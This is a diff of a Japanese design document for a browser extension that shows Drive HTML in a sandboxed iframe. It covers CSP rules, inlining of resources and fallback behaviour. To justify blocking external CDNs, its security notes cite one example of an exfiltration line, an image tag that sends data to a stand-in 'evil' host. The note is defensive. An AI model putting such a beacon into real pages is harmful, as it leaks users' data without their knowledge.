@@ -1,17 +1,17 @@
 # SANDBOX_PREVIEW - 自己完結 HTML のサンドボックス表示
 
-インライン `<script>` / `onclick` / `eval` を含む HTML を動かすため、**外部参照を持たない（1 ファイルで完結する）HTML はサンドボックス文脈で表示する**。複数ファイル構成（相対パスで CSS/JS/画像を参照）は従来どおり Service Worker（仮想サーバー）で解決する。第一段階の対応。
+インライン `<script>` / `onclick` / `eval` を含む HTML を動かすため、**自己完結 HTML と相対参照をすべてインライン化できた HTML はサンドボックス文脈で表示する**。インライン化できない HTML は従来表示にフォールバックし、CSS や画像を Service Worker（仮想サーバー）で解決して、見た目だけを表示する。
 
-> 背景・他案との比較は `SECURITY.md`（3.5）を参照。拡張ページの CSP（`script-src 'self' 'wasm-unsafe-eval'`）はインライン JS を実行できず、緩和もできない。一方サンドボックスページは別 CSP（`'unsafe-inline' 'unsafe-eval'` 可）だが、不透明オリジンのため SW が相対パスを横取り解決できない。両立しないので「構成で出し分ける」。
+> JavaScript を実行できるのは、サンドボックス側の CSP で許可されたインラインコードに限る。サンドボックスは不透明オリジンのため、描画前に SW が相対パスを解決する。拡張ページの応答に適用する防御は `SECURITY.md` の 4 節を参照。
 
 ## 1. 出し分けの判定
 
 エントリ HTML（ナビゲーション要求 = `request.mode === "navigate"`）を SW が取得した時点で、本文に **SW での解決が必要な相対サブリソース参照**があるかを判定する（`lib/html-analyze.ts` の `hasRelativeSubresource`）。
 
-| 構成 | 表示方法 | インライン JS |
-|------|---------|--------------|
-| 相対サブリソース参照が**無い**（1 ファイル完結） | サンドボックス表示 | 動く |
-| 相対サブリソース参照が**ある** | 従来どおり拡張ページ（SW が相対解決） | 動かない（従来制約） |
+| 構成 | 表示方法 | JavaScript |
+|------|---------|------------|
+| 相対サブリソース参照がない、またはすべてインライン化できた | サンドボックス表示 | インラインコードとして実行する |
+| 未解決の相対参照が残る、またはサイズ上限を超える | 拡張ページで従来表示（見た目だけを表示） | インライン JS と外部 JS の両方をブロックする |
 
 ### 「相対サブリソース参照」の定義
 
@@ -28,15 +28,15 @@
 `srcdoc` 直挿しは親（拡張ページ）の CSP を継承して動かないため使わない。**manifest の `sandbox.pages` に登録した固定ページ**を iframe で読み、`postMessage` で HTML 文字列を渡して描画する。
 
 1. SW がエントリ要求に対し、**ホストページ HTML** を生成して返す（`chrome-extension://<id>/preview/<sessionId>/<entry>`）。ホストページは拡張オリジンの普通の拡張ページ。中身は:
-   - 元の Drive HTML を `<script type="application/json" id="dwp-doc">`（`<` を `<` にして安全に埋め込み）
+   - 元の HTML またはインライン化済み HTML を `<script type="application/json" id="dwp-doc">` に格納する（`<` は `\u003c` に変換）
    - `<iframe src="<sandbox.html の絶対 URL>">`（`sandbox.html` は `preview/` 配下を避け、SW にインターセプトされない位置に置く）
-   - `<script src="<assets/preview-host.js の絶対 URL>">`（`'self'` の外部スクリプト＝拡張 CSP で OK）
+   - `<script src="<assets/preview-host.js の絶対 URL>">`（ホストページの応答 CSP で許可する唯一のスクリプト）
 2. `preview-host.js` が埋め込み HTML を読み、iframe ロード後に `postMessage({ type: "dwp_render", html })` を送る
 3. `sandbox.html`（manifest sandbox 登録＝緩い CSP）の受信スクリプトが `document.open()/write(html)/close()` で描画 → インライン `<script>`・`onclick`・`eval` が動く
 
 ```
-[Drive HTML]
-   │ SW: navigate かつ HTML かつ 相対参照なし
+[Drive / デモ HTML]
+   │ SW: navigate かつ 自己完結または全インライン化済み
    ▼
 [ホストページ(拡張ページ)] --iframe src--> [sandbox.html(緩いCSP)]
    │ doc を JSON 埋め込み                       ▲
@@ -81,14 +81,14 @@ CSP は privacy-first 方針（「通信先は Google API のみ」）に合わ�
 | インライン CSS（`<style>` / `style=`）の `url()` | data URI に置換 |
 
 - 相対パスの基準は「その参照を含むファイルの位置」。HTML は エントリの位置、CSS 内 `url()` はその CSS の位置を基準に `path-resolver.normalize` で解決する。
-- 取得は SW の `resolvePathCached`（メモ化）＋`getMediaRaw` を `ResourceFetcher` として渡す。
+- SW の `makeResourceFetcher` が取得元に応じて切り替える。Drive の場合は `resolvePathCached` と `getMediaRaw`、デモの場合は同梱のファイルマップを使う。
 - 累積サイズに上限を設け、超過時はインライン化を中断して従来表示へフォールバックする。
 
 ### 判定とフォールバック
 
 1. エントリ HTML に相対参照あり → インライン化を試みる
 2. インライン化後に相対参照が**残っていない**（完全に取り込めた）→ サンドボックス表示（インライン JS 動く）
-3. 取得失敗や **ESM（`<script type="module">`）** が残る → まだ相対参照ありと判定 → **従来表示（拡張ページ）にフォールバック**（リソースは SW が解決して表示される。インライン JS は動かないが破綻しない）
+3. 取得失敗や **ESM（`<script type="module">`）** で相対参照が残る → **従来表示（拡張ページ）にフォールバック**。SW は CSS や画像を解決して見た目を表示し、インライン JS と外部 JS の両方をブロックする。
 
 ESM はインライン化しても内部の `import './x'` が不透明オリジンで解決できないため、あえてインライン化せず残す（＝フォールバック）。実行時 `fetch('./x')` も同様に対象外。
 
@@ -96,10 +96,10 @@ ESM はインライン化しても内部の `import './x'` が不透明オリジ
 
 - サンドボックス内は不透明オリジンかつ `connect-src 'none'` のため、実行時の `fetch`/XHR による外部通信は不可（privacy-first 方針により意図的に遮断している）。
 - **外部 CDN（`<script src="https://…">` 等）は意図的に非対応**。sandbox CSP は `data:`/`blob:` 以外の外部読み込みを許さない。これはセキュリティ判断であり、`https:` を許すと CDN は動くようになる一方、`<img src="https://evil/?d=…">` のような **GET によるデータ流出（exfiltration）経路**が開く（`connect-src 'none'` では防げない）。流出経路をゼロにするため CDN は許可しない（詳細・他案比較は `SECURITY.md` 3.5）。CDN を参照するページはその部分のみ動かない（ローカル資産＋インライン JS は動く）。
-- **ESM（`<script type="module">`）と実行時 `fetch('./x')`** は救えない。前者は不透明オリジンで `import` が解決できず、後者は静的解析で追えないため。これらを含むページは従来表示にフォールバックする。
+- 相対 `src` を持つ **ESM（`<script type="module">`）** は相対参照として残るため、従来表示にフォールバックする。実行時の `fetch('./x')` は静的なインライン化の対象外であり、サンドボックスでは CSP によってブロックされる。
 - **`srcset` はインライン化しない**。data URI がカンマを含み srcset のカンマ区切り構文と衝突するため安全に書き換えできない。相対 `srcset` を持つページは `hasRelativeSubresource` が検知して従来表示にフォールバックする。
 - `allow-forms`/`allow-popups` を付けていないため、フォームの外部送信や `window.open` での外部遷移は動かない（プレビュー用途では不要かつ安全側の判断）。
-- **巨大な自己完結 HTML はサンドボックス化しない**。全文バッファ＋複製＋ホストページ生成で SW のメモリを圧迫するため、`Content-Length` が大ファイル閾値（`LARGE_FILE_THRESHOLD`）超なら従来表示にフォールバックする（その場合インライン JS は動かない）。
+- **巨大な自己完結 HTML はサンドボックス化しない**。全文バッファ＋複製＋ホストページ生成で SW のメモリを圧迫するため、`Content-Length` が大ファイル閾値（`LARGE_FILE_THRESHOLD`）超なら従来表示にフォールバックする。この場合もインライン JS と外部 JS の両方をブロックする。
 - 外部参照の検出は正規表現ベースの割り切り（DOMParser が SW に無いため）。無クオート属性（`<img src=logo.png>`）は対応済みだが、極端に変則的な記法は誤判定し得る。誤判定が「相対参照なし」側に倒れるとサンドボックス化され不透明オリジンで相対 src が解決できず**描画が崩れる**可能性がある（頻度は低い）。
 - サンドボックスは `chrome.*` 不可・拡張 API から隔離（セキュリティ上はむしろ望ましい）。
 
